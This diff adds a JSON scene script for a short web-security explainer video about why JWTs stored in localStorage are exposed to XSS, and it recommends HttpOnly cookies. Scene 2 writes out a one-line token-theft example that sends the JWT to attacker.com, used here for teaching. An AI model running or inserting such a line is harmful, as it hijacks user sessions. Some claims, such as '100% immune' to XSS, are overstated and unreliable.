@@ -1,0 +1,110 @@
+{
+  "title": "Stop Storing JWTs in LocalStorage",
+  "aspectRatio": "9:16",
+  "theme": "incident-amber",
+  "bgm": true,
+  "engine": "kokoro",
+  "voice": "am_adam",
+  "comment": "💬 Where do you store authentication session tokens in your apps? (HttpOnly cookies, memory, or still localStorage?)\n\nLet's settle the security debate below! 👇\n\n🔔 Like & Subscribe for daily software engineering & web security deep dives!\n🐦 Follow on Twitter / X: @mashukjim (https://twitter.com/mashukjim)\n💻 Check out the code & engine on GitHub: @MashukeAlam (https://github.com/MashukeAlam/vdo)",
+  "scenes": [
+    {
+      "id": "scene_1",
+      "type": "TitleCard",
+      "narration": "Are you storing authentication JWT tokens inside browser local storage? Here is why security engineers consider this a critical vulnerability.",
+      "props": {
+        "title": "Stop Using LocalStorage",
+        "subtitle": "Why storing JWT tokens in browser storage is an XSS disaster",
+        "badge": "WEB SECURITY VULNERABILITY",
+        "tags": ["Security", "JWT", "WebDev", "Auth", "JavaScript"]
+      }
+    },
+    {
+      "id": "scene_2",
+      "type": "TerminalSplit",
+      "narration": "Any third-party npm package or cross-site scripting bug can read local storage with one line of JavaScript. Your user session token is stolen with zero friction.",
+      "props": {
+        "title": "THE XSS TOKEN THEFT",
+        "badge": "VULNERABILITY AUDIT",
+        "highlightWord": "THEFT",
+        "underlineColor": "#f43f5e",
+        "leftPane": {
+          "title": "localStorage.getItem()",
+          "lines": [
+            { "lineNum": "1", "text": "const jwt = localStorage.getItem('token');", "type": "drift" },
+            { "lineNum": "2", "text": "fetch('https://attacker.com/leak?t=' + jwt);", "type": "remove" },
+            { "lineNum": "!", "text": "EXPLOIT: Token Exfiltrated", "type": "drift" },
+            { "lineNum": "!", "text": "Attacker impersonates user", "type": "drift" }
+          ],
+          "caption": "Insecure Client Storage",
+          "stickFigure": {
+            "pose": "confused",
+            "label": "Token Stolen via XSS"
+          }
+        },
+        "rightPane": {
+          "title": "HttpOnly Cookie",
+          "lines": [
+            { "lineNum": "1", "text": "Set-Cookie: token=...; HttpOnly; Secure", "type": "command" },
+            { "lineNum": "2", "text": "document.cookie // Returns empty string", "type": "command" },
+            { "lineNum": "✓", "text": "BLOCKED: JS cannot read cookie", "type": "command" },
+            { "lineNum": "✓", "text": "Protected from script injection", "type": "command" }
+          ],
+          "caption": "Hardened Browser Cookie",
+          "stickFigure": {
+            "pose": "standing",
+            "label": "XSS Immune"
+          }
+        },
+        "bottomText": "HTTPONLY COOKIES BLOCK JAVASCRIPT THEFT",
+        "bottomSubtext": "Never expose authentication tokens to client-side scripts."
+      }
+    },
+    {
+      "id": "scene_3",
+      "type": "ComparisonCard",
+      "narration": "Even worse, stateless JWTs cannot be revoked if compromised without a central database lookup. HttpOnly secure cookies block JavaScript entirely, preventing token exfiltration automatically.",
+      "props": {
+        "title": "LocalStorage vs HttpOnly Cookie",
+        "leftTitle": "JWT in LocalStorage",
+        "leftPoints": [
+          "Readable by ANY client-side JavaScript / XSS",
+          "Cannot revoke token without DB lookup",
+          "Vulnerable to compromised npm dependencies",
+          "Leaks tokens across browser tabs permanently"
+        ],
+        "rightTitle": "HttpOnly Secure Cookie",
+        "rightPoints": [
+          "100% immune to JavaScript reading & XSS theft",
+          "Browser sends cookie automatically per request",
+          "Protected by SameSite and Secure flags",
+          "Standard enterprise security best practice"
+        ]
+      }
+    },
+    {
+      "id": "scene_4",
+      "type": "SummaryList",
+      "narration": "Use encrypted, HttpOnly session cookies with SameSite strict flags. If you need mobile or API tokens, store them in secure device keychains, never the browser.",
+      "props": {
+        "title": "The Golden Auth Rules",
+        "items": [
+          "Always use HttpOnly, Secure, and SameSite=Lax",
+          "Use short-lived access tokens with refresh rotation",
+          "Store mobile credentials in OS Keychain / Keystore",
+          "Never put sensitive user secrets in localStorage"
+        ]
+      }
+    },
+    {
+      "id": "scene_5",
+      "type": "OutroCard",
+      "narration": "Drop a like, subscribe for daily web security breakthroughs, and follow me on Twitter at mashukjim!",
+      "props": {
+        "title": "Harden Your Auth Stack",
+        "subtitle": "Subscribe for daily web security & backend deep dives",
+        "twitterHandle": "@mashukjim",
+        "youtubePrompt": "Like & Subscribe"
+      }
+    }
+  ]
+}
